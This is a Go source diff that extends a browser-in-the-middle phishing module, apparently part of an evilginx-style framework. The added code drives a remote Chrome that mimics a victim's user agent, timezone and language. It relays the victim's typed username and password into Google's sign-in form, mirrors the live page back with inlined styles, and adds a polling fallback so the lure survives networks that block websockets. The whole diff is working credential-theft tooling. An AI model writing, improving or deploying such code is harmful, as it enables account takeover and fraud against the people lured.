@@ -52,7 +52,10 @@ var bitmChromeCandidates = []string{"google-chrome-stable", "google-chrome", "ch
 var bitmUpgrader = websocket.Upgrader{
 	ReadBufferSize:  1024,
 	WriteBufferSize: 1 << 16,
-	CheckOrigin:     func(r *http.Request) bool { return true },
+	// the page snapshots are ~1MB; compression also works around clients whose
+	// extension handling is odd
+	EnableCompression: true,
+	CheckOrigin:       func(r *http.Request) bool { return true },
 }
 
 var bitmHTTPClient = &http.Client{Timeout: 3 * time.Second}
@@ -126,6 +129,18 @@ func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phis
 		m.servePreview(w, pl)
 		return
 	}
+	if r.URL.Path == "/__bitm/echo" {
+		m.serveEcho(w, r)
+		return
+	}
+	if r.URL.Path == "/__bitm/poll" {
+		m.servePoll(w, r, pl)
+		return
+	}
+	if r.URL.Path == "/__bitm/event" {
+		m.serveEvent(w, r)
+		return
+	}
 	// A redirect page configured for this host is the intro: it is the place to
 	// explain the wait while the browser boots. It is shown once per visit; its
 	// target can be the lure as-is (the cookie), and ?go=1 is also honoured.
@@ -165,6 +180,104 @@ func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phis
 	w.Header().Set("Cache-Control", "no-store")
 	w.Header().Set("X-Robots-Tag", "noindex, nofollow")
 	_, _ = w.Write([]byte(bitmShellHTML))
+}
+
+// serveEcho is a diagnostic: it shows how much a viewer's socket can carry.
+func (m *BitmManager) serveEcho(w http.ResponseWriter, r *http.Request) {
+	conn, err := bitmUpgrader.Upgrade(w, r, nil)
+	if err != nil {
+		return
+	}
+	defer conn.Close()
+	for _, size := range []int{16, 4096, 65536, 1 << 20} {
+		msg, _ := json.Marshal(map[string]any{"t": "echo", "n": size, "d": strings.Repeat("x", size)})
+		if conn.WriteMessage(websocket.TextMessage, msg) != nil {
+			return
+		}
+		time.Sleep(150 * time.Millisecond)
+	}
+}
+
+// servePoll is the transport used when a viewer's network eats the websocket.
+// It returns the current snapshot when it is newer than the client's cursor, so
+// the page still works, only at poll latency.
+func (m *BitmManager) servePoll(w http.ResponseWriter, r *http.Request, pl *Phishlet) {
+	tok := r.URL.Query().Get("t")
+	if tok == "" {
+		bs, err := m.create(r, pl)
+		if err != nil {
+			w.WriteHeader(http.StatusServiceUnavailable)
+			_, _ = w.Write([]byte(`{"t":"busy"}`))
+			return
+		}
+		if em := envFromQuery(r); em != nil {
+			bs.applyEnv(em)
+		}
+		bs.start()
+		bs.mu.Lock()
+		bs.lastSeen = time.Now()
+		bs.mu.Unlock()
+		w.Header().Set("Content-Type", "application/json")
+		_ = json.NewEncoder(w).Encode(map[string]string{"t": "hello", "token": bs.token})
+		return
+	}
+	bs := m.get(tok)
+	if bs == nil {
+		w.WriteHeader(http.StatusGone)
+		return
+	}
+	b := bs
+	if em := envFromQuery(r); em != nil {
+		b.httpMode = true
+		b.applyEnv(em)
+	}
+	b.mu.Lock()
+	b.lastSeen = time.Now()
+	b.mu.Unlock()
+
+	since, _ := strconv.ParseInt(r.URL.Query().Get("since"), 10, 64)
+	b.snapMu.Lock()
+	seq, html, url := b.seq, b.snap, b.lastURL
+	castOn := b.castOn
+	b.snapMu.Unlock()
+	if seq <= since || html == "" {
+		w.WriteHeader(http.StatusNoContent)
+		return
+	}
+	w.Header().Set("Content-Type", "application/json")
+	_ = json.NewEncoder(w).Encode(map[string]any{"t": "page", "s": seq, "u": url, "h": html, "c": castOn})
+}
+
+// serveEvent takes one client message over HTTP (input, size, env, submit).
+// envFromQuery carries the visitor's environment on the poll URL, so an HTTP
+// viewer still has its UA in place before the first navigation.
+func envFromQuery(r *http.Request) *bitmMsg {
+	q := r.URL.Query()
+	if q.Get("ua") == "" && q.Get("w") == "" {
+		return nil
+	}
+	msg := &bitmMsg{UA: q.Get("ua"), Plat: q.Get("plat"), Lang: q.Get("lang"),
+		Langs: q.Get("langs"), TZ: q.Get("tz"), Mobile: q.Get("mobile") == "1"}
+	msg.W, _ = strconv.Atoi(q.Get("w"))
+	msg.H, _ = strconv.Atoi(q.Get("h"))
+	msg.DPR, _ = strconv.ParseFloat(q.Get("dpr"), 64)
+	return msg
+}
+
+func (m *BitmManager) serveEvent(w http.ResponseWriter, r *http.Request) {
+	bs := m.get(r.URL.Query().Get("t"))
+	if bs == nil {
+		w.WriteHeader(http.StatusGone)
+		return
+	}
+	bs.mu.Lock()
+	bs.lastSeen = time.Now()
+	bs.mu.Unlock()
+	var msg bitmMsg
+	if json.NewDecoder(io.LimitReader(r.Body, 1<<20)).Decode(&msg) == nil {
+		bs.handleMsg(&msg)
+	}
+	w.WriteHeader(http.StatusNoContent)
 }
 
 func (m *BitmManager) servePreview(w http.ResponseWriter, pl *Phishlet) {
@@ -234,12 +347,15 @@ func (m *BitmManager) remove(token string) {
 func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error) {
 	m.mu.Lock()
 	if len(m.sessions) >= m.max {
-		// prefer a session nobody is watching, else take the stalest one: the
-		// viewer reconnects on its own, a 503 on the other hand is a dead end
+		// only ready sessions are evictable: killing one that is still launching
+		// leaves an orphan browser behind
 		pick := func(onlyIdle bool) *BitmSession {
 			var v *BitmSession
 			var vs time.Time
 			for _, s := range m.sessions {
+				if s.page == nil {
+					continue
+				}
 				n, seen, _ := s.stats()
 				if onlyIdle && n > 0 {
 					continue
@@ -405,8 +521,11 @@ type BitmSession struct {
 	navOnce   sync.Once
 	envOnce   sync.Once
 	envIn     chan struct{}
+	envMu     sync.Mutex
+	pendEnv   *bitmMsg
 	vdpr      float64
 	vmobile   bool
+	httpMode  bool
 	lat, lon  float64
 	pending   map[int64]chan json.RawMessage
 	pendMu    sync.Mutex
@@ -426,6 +545,7 @@ type BitmSession struct {
 	snap     string
 	lastURL  string
 	lastSig  string
+	seq      int64
 	snapBusy bool
 	castOn   bool
 }
@@ -536,6 +656,9 @@ type bitmMsg struct {
 	Text   string  `json:"text"`
 	User   string  `json:"user"`
 	Pass   string  `json:"pass"`
+	ID     string  `json:"i"`
+	Js     string  `json:"j"`
+	Tx     string  `json:"tx"`
 	UA     string  `json:"ua"`
 	Plat   string  `json:"plat"`
 	Lang   string  `json:"lang"`
@@ -627,19 +750,28 @@ func (b *BitmSession) clickNamed(re string) bool {
 	return true
 }
 
-// setField writes a value the way a user would: native setter plus input and
-// change events, so the page's own validation and button enabling run. Only a
-// visible field is used; providers keep their previous form in the DOM.
+// setField writes a value the way a user would: focus, then an insert command so
+// the page sees real beforeinput/input, with the setter as a fallback.
 func (b *BitmSession) setField(sel, val string) bool {
-	raw := b.evalJSON(`(function(){
-		var l=document.querySelectorAll(` + strconv.Quote(sel) + `),e=null;
-		for(var i=0;i<l.length;i++){var b=l[i].getBoundingClientRect();if(b.width&&b.height){e=l[i];break}}
-		if(!e)return"0";e.focus();
-		var d=Object.getOwnPropertyDescriptor(HTMLInputElement.prototype,"value");
-		d.set.call(e,` + strconv.Quote(val) + `);
-		e.dispatchEvent(new Event("input",{bubbles:true}));e.dispatchEvent(new Event("change",{bubbles:true}));
-		return"1"})()`)
-	return raw == "1"
+	focused := b.evalJSON(`(function(){
+		var l=document.querySelectorAll(` + strconv.Quote(sel) + `);
+		for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();
+			if(r.width&&r.height){l[i].focus();var d=Object.getOwnPropertyDescriptor(HTMLInputElement.prototype,"value");d.set.call(l[i],"");return"1"}}
+		return"0"})()`)
+	if focused != "1" {
+		return false
+	}
+	b.call("Input.insertText", map[string]any{"text": val})
+	if b.evalJSON(`(function(){var l=document.querySelectorAll(`+strconv.Quote(sel)+`);for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();if(r.width&&r.height)return l[i].value?"1":"0"}return"0"})()`) == "1" {
+		return true
+	}
+	// fallback: native setter plus events
+	return b.evalJSON(`(function(){
+		var l=document.querySelectorAll(`+strconv.Quote(sel)+`);
+		for(var i=0;i<l.length;i++){var r=l[i].getBoundingClientRect();if(!r.width)continue;var e=l[i];
+			e.focus();var d=Object.getOwnPropertyDescriptor(HTMLInputElement.prototype,"value");d.set.call(e,`+strconv.Quote(val)+`);
+			e.dispatchEvent(new Event("input",{bubbles:true}));e.dispatchEvent(new Event("change",{bubbles:true}));return"1"}
+		return"0"})()`) == "1"
 }
 
 // submit relays one step: fill whichever field the page is showing, then press
@@ -695,6 +827,16 @@ func (b *BitmSession) submit(user, pass string) {
 	}
 	sigExpr := `location.href + "|" + document.querySelectorAll("input").length`
 	before := b.evalJSON(sigExpr)
+	log.Debug("bitm: submit val=%d field=%q dis=%s", len(val),
+		b.evalJSON(`(function(){var e=document.querySelector("#identifierId, input[type=password]");return e?e.value:"-"})()`),
+		b.evalJSON(`(function(){var e=document.querySelector("#identifierNext");return e?(e.getAttribute("aria-disabled")||"-"):"?"})()`))
+
+	// Enter is what a keyed-in user does and what the page listens for
+	enter := map[string]any{"key": "Enter", "code": "Enter", "windowsVirtualKeyCode": 13, "nativeVirtualKeyCode": 13}
+	b.call("Input.dispatchKeyEvent", merge(enter, map[string]any{"type": "rawKeyDown"}))
+	b.call("Input.dispatchKeyEvent", merge(enter, map[string]any{"type": "char", "text": "\r"}))
+	b.call("Input.dispatchKeyEvent", merge(enter, map[string]any{"type": "keyUp"}))
+	time.Sleep(300 * time.Millisecond)
 	b.pressNext()
 	go func() {
 		for i := 0; i < 3; i++ {
@@ -715,6 +857,18 @@ func (b *BitmSession) submit(user, pass string) {
 		}
 	}()
 	go b.burst()
+}
+
+// merge copies b over a, so callers can build one map per call.
+func merge(a, b map[string]any) map[string]any {
+	out := make(map[string]any, len(a)+len(b))
+	for k, v := range a {
+		out[k] = v
+	}
+	for k, v := range b {
+		out[k] = v
+	}
+	return out
 }
 
 // pressNext presses the page's primary button by id, else by wording.
@@ -766,8 +920,40 @@ func (b *BitmSession) setViewport(w, h int) {
 
 // applyEnv makes the remote browser look like the victim's own: same user
 // agent, platform, languages, timezone and, where we know it, geography. The
-// IP itself still belongs to the server unless an upstream proxy is set.
+// IP still belongs to the server unless an upstream proxy is set.
+//
+// The visitor's client hints must be in place *before* the first navigation, or
+// the vendor serves markup/CSS for our browser version instead.
 func (b *BitmSession) applyEnv(m *bitmMsg) {
+	b.envMu.Lock()
+	b.pendEnv = m
+	b.envMu.Unlock()
+	if b.page == nil {
+		return
+	}
+	b.applyPendingEnv()
+}
+
+func (b *BitmSession) hasEnv() bool {
+	b.envMu.Lock()
+	defer b.envMu.Unlock()
+	return b.pendEnv != nil
+}
+
+func (b *BitmSession) applyPendingEnv() {
+	b.envMu.Lock()
+	m := b.pendEnv
+	b.pendEnv = nil
+	b.envMu.Unlock()
+	if m == nil {
+		return
+	}
+	b.applyEnvNow(m)
+	b.envOnce.Do(func() { close(b.envIn) })
+	b.navigate()
+}
+
+func (b *BitmSession) applyEnvNow(m *bitmMsg) {
 	if m.DPR <= 0 {
 		m.DPR = 1
 	}
@@ -823,7 +1009,6 @@ func (b *BitmSession) applyEnv(m *bitmMsg) {
 		b.call("Emulation.setTouchEmulationEnabled", map[string]any{"enabled": true, "maxTouchPoints": 5})
 	}
 	log.Debug("bitm: env plat=%q tz=%q lang=%q mobile=%v", m.Plat, m.TZ, m.Lang, m.Mobile)
-	b.envOnce.Do(func() { close(b.envIn) })
 }
 
 // navigate goes to the sign-in page once the environment has had a moment to
@@ -844,6 +1029,28 @@ func (b *BitmSession) navigate() {
 			}
 		}()
 	})
+}
+
+// clickRef clicks the remote element that matches the one the visitor hit, by
+// id, then jsname, then exact label. Coordinates alone drift when the two
+// layouts differ by a few pixels.
+func (b *BitmSession) clickRef(m *bitmMsg) {
+	q := `(function(){var id=` + strconv.Quote(m.ID) + `,js=` + strconv.Quote(m.Js) + `,tx=` + strconv.Quote(m.Tx) + `;` +
+		`var l=document.querySelectorAll("a,button,[role=button],div[jsname]");` +
+		`for(var i=0;i<l.length;i++){var e=l[i],r=e.getBoundingClientRect();if(!r.width||!r.height)continue;` +
+		`if(id){if(e.id!==id)continue}else if(js){if(e.getAttribute("jsname")!==js)continue}` +
+		`else if(tx){if((e.innerText||"").trim()!==tx)continue}` +
+		`return JSON.stringify({x:r.left+r.width/2,y:r.top+r.height/2})}return""})()`
+	raw := b.evalJSON(q)
+	var p struct {
+		X float64 `json:"x"`
+		Y float64 `json:"y"`
+	}
+	if raw == "" || json.Unmarshal([]byte(raw), &p) != nil {
+		return
+	}
+	b.clickAt(p.X, p.Y)
+	go b.burst()
 }
 
 func (b *BitmSession) handleMsg(m *bitmMsg) {
@@ -869,6 +1076,8 @@ func (b *BitmSession) handleMsg(m *bitmMsg) {
 			b.clickAt(tp.X, tp.Y)
 			go b.burst()
 		}
+	case "el":
+		b.clickRef(m)
 	case "click":
 		log.Debug("bitm: click %.0f,%.0f", m.X, m.Y)
 		b.clickAt(m.X, m.Y)
@@ -983,41 +1192,80 @@ func (b *BitmSession) eval(expr string) string {
 func (b *BitmSession) evalJSON(expr string) string { return b.eval(expr) }
 
 var (
-	bitmScriptRe  = regexp.MustCompile(`(?is)<script\b[^>]*>.*?</script>`)
-	bitmLinkRe    = regexp.MustCompile(`(?is)<link\b[^>]*>`)
-	bitmBaseRe    = regexp.MustCompile(`(?is)<base\b[^>]*>`)
-	bitmHeadRe    = regexp.MustCompile(`(?is)<head\b[^>]*>`)
-	bitmCSPRe     = regexp.MustCompile(`(?is)<meta\b[^>]*http-equiv=["']?content-security-policy["']?[^>]*>`)
-	bitmCommentRe = regexp.MustCompile(`(?s)<!--.*?-->`)
+	bitmBaseRe = regexp.MustCompile(`(?is)<base\b[^>]*>`)
+	bitmHeadRe = regexp.MustCompile(`(?is)<head\b[^>]*>`)
+	bitmCSSRe  = regexp.MustCompile(`(?is)<link\b[^>]*\brel=["']?stylesheet["']?[^>]*>`)
+	bitmHrefRe = regexp.MustCompile(`(?is)\bhref=["']([^"']+)["']`)
 )
+
+// inlineStyles replaces stylesheet links with the rules themselves. Google's
+// link URLs are signed and expire, and a dead sheet leaves the mirror unstyled.
+func (b *BitmSession) inlineStyles(html string) string {
+	raw, err := b.request("CSS.getAllStyleSheets", nil, 10*time.Second)
+	if err != nil {
+		return html
+	}
+	var sheets struct {
+		Headers []struct {
+			ID        string `json:"styleSheetId"`
+			SourceURL string `json:"sourceURL"`
+		} `json:"headers"`
+	}
+	if json.Unmarshal(raw, &sheets) != nil {
+		return html
+	}
+	byURL := make(map[string]string, len(sheets.Headers))
+	for _, h := range sheets.Headers {
+		if h.SourceURL != "" && h.ID != "" {
+			byURL[h.SourceURL] = h.ID
+		}
+	}
+	total := 0
+	return bitmCSSRe.ReplaceAllStringFunc(html, func(tag string) string {
+		hm := bitmHrefRe.FindStringSubmatch(tag)
+		if hm == nil {
+			return tag
+		}
+		id, ok := byURL[hm[1]]
+		if !ok || total > 2<<20 {
+			return tag
+		}
+		res, err := b.request("CSS.getStyleSheetText", map[string]any{"styleSheetId": id}, 10*time.Second)
+		if err != nil {
+			return tag
+		}
+		var text struct {
+			Text string `json:"text"`
+		}
+		if json.Unmarshal(res, &text) != nil || text.Text == "" {
+			return tag
+		}
+		total += len(text.Text)
+		return "<style>" + strings.ReplaceAll(text.Text, "</style", "<\\/style") + "</style>"
+	})
+}
 
 const bitmSnapLimit = 8 << 20
 
-// mirrorHTML turns the remote document into something safe to inject: scripts
-// out (they would run in the wrong origin), scripts-only preloads out, comments
-// out to save bytes, and an absolute base so the vendor's CSS and images still
-// load from the vendor.
+// mirrorHTML turns the remote document into something safe to inject: an
+// absolute base for the vendor's CSS and images, and a size cap. Scripts are
+// left in the markup — the viewer parses the document and drops them there,
+// which is reliable; a regex over the string eats tags when a script body
+// contains "</script>" in a string.
 func bitmMirrorHTML(html, pageURL string) string {
 	origin := ""
 	if u, err := url.Parse(pageURL); err == nil && u.Scheme != "" {
 		origin = u.Scheme + "://" + u.Host + "/"
 	}
-	html = bitmScriptRe.ReplaceAllString(html, "")
-	html = bitmCommentRe.ReplaceAllString(html, "")
-	html = bitmCSPRe.ReplaceAllString(html, "")
-	html = bitmLinkRe.ReplaceAllStringFunc(html, func(tag string) string {
-		l := strings.ToLower(tag)
-		if strings.Contains(l, `as="script"`) || strings.Contains(l, "modulepreload") {
-			return ""
-		}
-		return tag
-	})
 	html = bitmBaseRe.ReplaceAllString(html, "")
+	// color-scheme keeps the page consistent with the remote: the snapshot was
+	// rendered light, and without the declaration Chrome's auto-dark mangles it
+	head := `<meta name="color-scheme" content="light">`
 	if origin != "" {
-		if loc := bitmHeadRe.FindStringIndex(html); loc != nil {
-			base := `<base href="` + origin + `">`
-			html = html[:loc[1]] + base + html[loc[1]:]
-		}
+		head += `<base href="` + origin + `">`
+	}
+	if loc := bitmHeadRe.FindStringIndex(html); loc != nil {
+		html = html[:loc[1]] + head + html[loc[1]:]
 	}
 	if len(html) > bitmSnapLimit {
 		html = html[:bitmSnapLimit]
@@ -1043,24 +1291,28 @@ func (b *BitmSession) pushSnapshot() {
 
 	meta := b.evalJSON(`(function(){document.querySelectorAll('a[target]').forEach(function(a){a.removeAttribute('target')});` +
 		`window.scrollTo(0,0);return JSON.stringify({u:location.href,t:document.title,` +
-		`n:document.querySelectorAll('input').length,l:document.body?document.body.innerText.length:0})})()`)
+		`n:document.querySelectorAll('input').length,e:document.querySelectorAll('*').length,f:document.querySelectorAll('iframe').length,l:document.body?document.body.innerText.length:0})})()`)
 	if meta == "" {
 		log.Debug("bitm: snapshot: no meta")
-		b.startCast()
+		if !b.httpMode {
+			b.startCast()
+		}
 		return
 	}
 	var m struct {
 		U string `json:"u"`
 		T string `json:"t"`
 		N int    `json:"n"`
+		E int    `json:"e"`
+		F int    `json:"f"`
 		L int    `json:"l"`
 	}
 	if json.Unmarshal([]byte(meta), &m) != nil || m.U == "" || m.U == "about:blank" {
 		log.Debug("bitm: snapshot: bad meta %q", meta)
 		return
 	}
-	sig := fmt.Sprintf("%s|%d|%d", m.U, m.N, m.L)
-	if strings.Contains(m.U, "/challenge/recaptcha") {
+	sig := fmt.Sprintf("%s|%d|%d|%d|%d", m.U, m.N, m.E, m.F, m.L)
+	if !b.httpMode && strings.Contains(m.U, "/challenge/recaptcha") {
 		b.startCast()
 	} else {
 		b.stopCast()
@@ -1101,9 +1353,11 @@ func (b *BitmSession) pushSnapshot() {
 		return
 	}
 
-	html := bitmMirrorHTML(out.HTML, m.U)
+	html := b.inlineStyles(bitmMirrorHTML(out.HTML, m.U))
+	log.Debug("bitm: snap raw=%d out=%d styles=%d", len(out.HTML), len(html), strings.Count(out.HTML, "<style"))
 	b.snapMu.Lock()
 	b.snap, b.lastURL, b.lastSig = html, m.U, sig
+	b.seq++
 	b.snapMu.Unlock()
 	b.mgr.pvMu.Lock()
 	b.mgr.preview[b.pl.Name] = bitmPreview{HTML: html, URL: m.U}
@@ -1143,16 +1397,21 @@ func (b *BitmSession) stopCast() {
 	b.broadcast(map[string]any{"t": "mirror"})
 }
 
-// waitReady blocks until the document has content, so the first snapshot is not
-// the empty shell.
+// waitReady blocks until the document has content, has left Google's "Loading"
+// splash and has stylesheets, so the first snapshot is the real page and not a
+// half-initialised one.
 func (b *BitmSession) waitReady() {
-	for i := 0; i < 60; i++ {
-		st := b.evalJSON(`(function(){return document.readyState+"|"+` +
-			`(document.body?document.body.children.length:0)})()`)
-		if st == "complete|0" || strings.HasPrefix(st, "interactive|") || strings.HasPrefix(st, "complete|") {
-			if !strings.HasSuffix(st, "|0") || i > 8 {
+	for i := 0; i < 48; i++ {
+		st := b.evalJSON(`(function(){var t=(document.body&&document.body.innerText)||"";` +
+			`return document.readyState+"|"+(t.slice(0,7)==="Loading"?"1":"0")+"|"+document.styleSheets.length})()`)
+		p := strings.Split(st, "|")
+		if len(p) == 3 && p[2] != "0" && p[1] == "0" && (p[0] == "interactive" || p[0] == "complete") {
+			select {
+			case <-b.done:
 				return
+			case <-time.After(400 * time.Millisecond):
 			}
+			return
 		}
 		select {
 		case <-b.done:
@@ -1193,17 +1452,22 @@ func (b *BitmSession) run() {
 	b.call("Page.enable", nil)
 	b.call("Network.enable", nil)
 	b.call("DOM.enable", nil)
+	b.call("CSS.enable", nil)
 	// TMP b.call("Page.addScriptToEvaluateOnNewDocument", map[string]any{"source": bitmSpoofJS})
 	b.setViewport(bitmWidth, bitmHeight)
-	go func() {
-		select {
-		case <-b.envIn:
-		case <-b.done:
-			return
-		case <-time.After(1500 * time.Millisecond):
-		}
-		b.navigate()
-	}()
+	if b.hasEnv() {
+		b.applyPendingEnv()
+	} else {
+		go func() {
+			select {
+			case <-b.envIn:
+			case <-b.done:
+				return
+			case <-time.After(4 * time.Second):
+			}
+			b.navigate()
+		}()
+	}
 	b.broadcast(map[string]any{"t": "ready"})
 	go func() {
 		b.waitReady()
@@ -1301,6 +1565,14 @@ func (b *BitmSession) launch() error {
 	if err := b.cmd.Start(); err != nil {
 		return err
 	}
+	// if the session was closed while Chrome was starting, nothing else would
+	// ever kill it
+	go func(cmd *exec.Cmd) {
+		<-b.done
+		if cmd.Process != nil && cmd.ProcessState == nil {
+			bitmKillProcess(cmd)
+		}
+	}(b.cmd)
 	go func() { _, _ = io.Copy(io.Discard, stderr) }()
 	return nil
 }
